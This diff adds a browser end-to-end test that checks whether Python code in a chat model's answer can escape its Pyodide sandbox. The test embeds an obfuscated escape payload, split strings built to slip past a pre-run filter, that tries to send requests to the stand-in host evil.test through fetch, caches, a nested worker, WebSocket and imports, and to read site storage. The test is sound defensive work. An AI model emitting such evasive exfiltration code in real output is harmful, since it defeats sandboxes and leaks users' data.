@@ -235,3 +235,99 @@ test("a crash offers \"Ask about this error\", which sends the code as edited an
   await expect(page.getByRole("button", { name: "Ask about this error" })).toBeVisible();
   await expect(page.getByRole("button", { name: "Ask about this error" })).not.toHaveClass(/fresh/);
 });
+
+test("code from answers can't send data anywhere or touch the site's storage, even when written to slip past the pre-run filter", async ({ page, baseURL }) =>
+{
+  // The escape attempts that worked before the sandbox (2026-11-30), plus every other kind of request.
+  // The nested worker matters most: its network APIs are the browser's originals (nothing replaced),
+  // so only the sandbox's security policy can stop it.
+  const escape = String.raw`
+js = __import__("j" + "s")
+ffi = __import__("pyodide.ffi", fromlist=["to_js"])
+asyncio = __import__("asyncio")
+U = "ht" + "tp://evil.test/"
+W = "w" + "s://evil.test/"
+
+async def attempt(name, step):
+    try:
+        print(name, "->", await step())
+    except Exception as e:
+        print(name, "-> blocked")
+
+async def fetch_it():
+    return await js.fetch(U + "fetch")
+
+async def cache_add():
+    c = await getattr(js.caches, "op" + "en")("probe")
+    await c.add(U + "cache")
+    return "sent"
+
+async def nested_worker():
+    src = ";".join([
+        "fet" + "ch('" + U + "w-fetch').catch(()=>{})",
+        "try{new WebSocket('" + W + "w-ws')}catch(e){}",
+        "try{const x=new XMLHttpRequest();x['op'+'en']('GET','" + U + "w-xhr');x.send()}catch(e){}",
+        "try{new EventSource('" + U + "w-events')}catch(e){}",
+        "try{importScripts('" + U + "w-script.js')}catch(e){}",
+        "im" + "port('" + U + "w-module.js').catch(()=>{})",
+    ])
+    blob = js.Blob.new(ffi.to_js([src]), ffi.to_js({"type": "text/javascript"}, dict_converter=js.Object.fromEntries))
+    js.Worker.new(js.URL.createObjectURL(blob))
+    await asyncio.sleep(1.5)
+    return "started"
+
+async def script_import():
+    return await js.eval("im" + "port('" + U + "module.js')")
+
+async def read_models():
+    return list(await js.caches.keys())
+
+async def open_db():
+    return getattr(js.indexedDB, "op" + "en")("computer-query-dev").readyState
+
+await attempt("fetch", fetch_it)
+await attempt("cache", cache_add)
+await attempt("worker", nested_worker)
+await attempt("import", script_import)
+await attempt("models", read_models)
+await attempt("dev data", open_db)
+`;
+  const appOrigin = new URL(baseURL!).origin;
+  const isOutside = (url: string): boolean => /^(https?|wss?):/.test(url) && new URL(url).origin !== appOrigin;
+  const leaked: string[] = [];
+  const blockedBy: string[] = [];
+
+  // Every request from the page, the sandbox frame and any worker. One that completes, or reaches the
+  // network (the route below), leaked. Attempts the browser stops are reported as failed, with the reason.
+  page.context().on("requestfinished", (r) =>
+  {
+    if (isOutside(r.url())) leaked.push(r.url());
+  });
+  page.context().on("requestfailed", (r) =>
+  {
+    if (isOutside(r.url())) blockedBy.push(r.failure()?.errorText ?? "");
+  });
+  await page.context().route(/evil\.test/, (route) =>
+  {
+    leaked.push(route.request().url());
+
+    return route.fulfill({ status: 200, body: "ok" });
+  });
+  await setup(page, { settings: {}, replies: ["```python\n" + escape + "\n```"] });
+  await page.goto("/");
+  await modelReady(page);
+  await send(page, "Try to escape");
+
+  const output = lastMessage(page).locator(".code-output pre");
+
+  await expect(output).toContainText("dev data ->", { timeout: 60_000 });
+  await expect(output).toContainText("fetch -> blocked");
+  await expect(output).toContainText("cache -> blocked");
+  await expect(output).toContainText("import -> blocked");
+  await expect(output).toContainText("models -> blocked");
+  await expect(output).toContainText("dev data -> blocked");
+  expect(leaked).toEqual([]);
+  // The nested worker's attempts are stopped by the sandbox's security policy itself.
+  expect(blockedBy.length).toBeGreaterThan(0);
+  expect(blockedBy.every((reason) => reason === "csp")).toBe(true);
+});
